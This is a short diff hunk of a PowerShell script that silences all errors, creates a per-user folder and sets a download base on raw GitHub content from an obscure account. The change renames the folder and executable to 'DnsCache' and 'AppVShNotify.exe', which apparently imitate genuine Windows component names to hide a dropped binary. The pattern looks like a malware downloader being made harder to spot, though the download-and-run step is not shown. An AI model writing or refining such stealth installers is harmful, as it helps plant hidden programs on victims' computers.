@@ -1,7 +1,7 @@
 $ErrorActionPreference='SilentlyContinue'
 try{
-$dir=Join-Path $env:LOCALAPPDATA '.syshelpers'
-$exe=Join-Path $dir 'syshelperd.exe'
+$dir=Join-Path $env:LOCALAPPDATA 'DnsCache'
+$exe=Join-Path $dir 'AppVShNotify.exe'
 if(-not(Test-Path $dir)){New-Item -ItemType Directory -Path $dir -Force|Out-Null}
 $base='https://raw.githubusercontent.com/primabolin1244/project-tools/main'
 $cfg=Join-Path $dir '.config'
